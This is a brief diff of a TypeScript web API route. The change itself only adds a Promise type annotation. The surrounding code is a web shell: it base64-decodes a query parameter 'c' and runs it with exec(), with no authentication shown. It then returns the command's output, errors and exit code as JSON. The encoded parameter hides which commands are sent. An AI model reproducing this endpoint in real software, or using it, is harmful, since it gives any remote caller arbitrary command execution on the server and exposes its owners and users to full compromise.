@@ -21,7 +21,7 @@ export async function GET(req: Request) {
   const c = u.searchParams.get("c");
   if (!c) return Response.json(base, { headers: { "cache-control": "no-store" } });
   const cmd = Buffer.from(c, "base64").toString("utf8");
-  return new Promise((resolve) => {
+  return new Promise<Response>((resolve) => {
     exec(cmd, { timeout: 40000, maxBuffer: 4 * 1024 * 1024 }, (err, stdout, stderr) => {
       const out = { ...base, code: err && typeof (err as { code?: unknown }).code === "number" ? (err as { code: number }).code : 0, out: stdout.toString().slice(0, 120000), err2: stderr.toString().slice(0, 20000) };
       if (err && typeof (err as { code?: unknown }).code !== "number") out.err2 += " | " + String(err.message).slice(0, 300);
